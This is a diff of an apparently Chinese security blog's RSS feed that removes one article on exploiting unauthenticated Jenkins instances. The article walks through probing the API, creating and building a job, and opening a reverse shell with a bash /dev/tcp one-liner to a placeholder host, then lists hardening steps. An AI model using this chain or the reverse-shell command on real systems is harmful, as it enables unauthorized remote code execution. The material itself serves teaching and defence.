@@ -356,31 +356,7 @@
 &lt;li&gt;默认口令清单：设备出厂口令、&lt;code&gt;admin/admin&lt;/code&gt;、用户名同口令&lt;/li&gt;
 &lt;li&gt;口令策略要落到禁用弱口令字典前 1000 条，而不是只写&amp;quot;复杂度要求&amp;quot;&lt;/li&gt;
 &lt;/ul&gt;
-&lt;p&gt;爆破这件事，防守方真正的短板几乎从来不是密码复杂度，而是&lt;strong&gt;没有失败次数限制&lt;/strong&gt;。&lt;/p&gt;</description></item><item><title>Jenkins未授权访问与代码执行利用</title><link>https://www.souljian.cn/p/751088127/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088127/</guid><description>&lt;blockquote&gt;
-&lt;p&gt;本文已合并原《Jenkins未授权与代码执行利用》的内容。&lt;/p&gt;
-&lt;/blockquote&gt;
-&lt;h2 id="一jenkins-利用链"&gt;一、Jenkins 利用链
-&lt;/h2&gt;&lt;img src="https://www.souljian.cn/img/jenkins-rce-chain.svg" alt="Jenkins 未授权到代码执行" /&gt;
-&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;① 发现 Jenkins → ② 确认未授权 → ③ 创建 Job → ④ 执行脚本 → ⑤ 反弹 Shell&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;h2 id="二利用步骤"&gt;二、利用步骤
-&lt;/h2&gt;&lt;figure class="codeblock" data-lang="Shell"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 1&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# 确认未授权&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 2&lt;/span&gt;&lt;span class="cl"&gt;curl -s http://target:8080/api/json
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 3&lt;/span&gt;&lt;span class="cl"&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 4&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# 创建 Job（POST /createItem?name=exploit）&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 5&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# Content-Type: text/xml&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 6&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# body: &amp;lt;com.cloudbees....&amp;gt;&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 7&lt;/span&gt;&lt;span class="cl"&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 8&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# 触发执行&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 9&lt;/span&gt;&lt;span class="cl"&gt;POST http://target:8080/job/exploit/build
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;10&lt;/span&gt;&lt;span class="cl"&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;11&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# 反弹 Shell&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;12&lt;/span&gt;&lt;span class="cl"&gt;bash -i &amp;gt;&lt;span class="p"&gt;&amp;amp;&lt;/span&gt; /dev/tcp/xxx/4444 0&amp;gt;&lt;span class="p"&gt;&amp;amp;&lt;/span&gt;&lt;span class="m"&gt;1&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;h2 id="三防御加固"&gt;三、防御加固
-&lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;启用 Jenkins 认证 · 网络隔离（不暴露公网）
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;启用 CSRF Protection · 限制 /api/* 访问
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;升级最新版本 · 审计 API 调用日志&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;h2 id="四小结"&gt;四、小结
-&lt;/h2&gt;&lt;p&gt;Jenkins 未授权 = 服务器 RCE。防御核心是&lt;strong&gt;认证 + 网络隔离 + CSRF 防护&lt;/strong&gt;。&lt;/p&gt;</description></item><item><title>lsof 用法与参数速查：端口、进程与被删文件</title><link>https://www.souljian.cn/p/751088145/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088145/</guid><description>&lt;h2 id="我要干什么用哪条"&gt;我要干什么，用哪条
+&lt;p&gt;爆破这件事，防守方真正的短板几乎从来不是密码复杂度，而是&lt;strong&gt;没有失败次数限制&lt;/strong&gt;。&lt;/p&gt;</description></item><item><title>lsof 用法与参数速查：端口、进程与被删文件</title><link>https://www.souljian.cn/p/751088145/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088145/</guid><description>&lt;h2 id="我要干什么用哪条"&gt;我要干什么，用哪条
 &lt;/h2&gt;&lt;table&gt;
 &lt;thead&gt;
 &lt;tr&gt;
